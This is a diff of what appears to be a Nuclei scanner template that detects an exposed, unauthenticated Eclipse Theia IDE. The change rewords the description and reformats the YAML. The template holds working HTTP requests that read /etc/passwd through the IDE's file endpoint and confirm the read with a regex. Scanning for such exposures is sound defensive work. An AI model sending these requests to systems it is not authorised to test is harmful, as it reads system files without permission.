@@ -4,10 +4,10 @@ info:
   name: Eclipse Theia IDE - LFI to RCE
   author: 0x_Akoko
   severity: critical
-  description: |
-    Detected Eclipse Theia IDE was exposed without authentication, allowing unauthenticated attackers to access the web-based IDE with terminal capabilities, file system access, and arbitrary command execution.
+  description: |-
+    The Eclipse Theia IDE is openly accessible without a login. This allows unauthorized users to access system files and run commands, posing a critical security risk. The IT team should immediately secure this IDE with strong authentication.
   reference:
-    - https://theia-ide.org/
+  - https://theia-ide.org/
   metadata:
     verified: true
     max-request: 2
@@ -16,30 +16,30 @@ info:
 flow: http(1) && http(2)
 
 http:
-  - raw:
-      - |
-        GET /files/?uri=file:///etc/passwd HTTP/1.1
-        Host: {{Hostname}}
+- raw:
+  - |
+    GET /files/?uri=file:///etc/passwd HTTP/1.1
+    Host: {{Hostname}}
 
-      - |
-        GET /files/download/?id={{file_id}} HTTP/1.1
-        Host: {{Hostname}}
+  - |
+    GET /files/download/?id={{file_id}} HTTP/1.1
+    Host: {{Hostname}}
 
-    extractors:
-      - type: json
-        name: file_id
-        part: body
-        internal: true
-        json:
-          - '.id'
+  extractors:
+  - type: json
+    name: file_id
+    part: body
+    internal: true
+    json:
+    - '.id'
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 490a0046304402202425e2dd0ea16bf384297a9fb2910477a2ce49ae3ac6845cfdfa452f7bd299a2022017703b737fca83273e4f7b0222b243b64bfba54bb78c5ffe0cf3218e21681836:922c64590222798bb761d5b6d8e72950
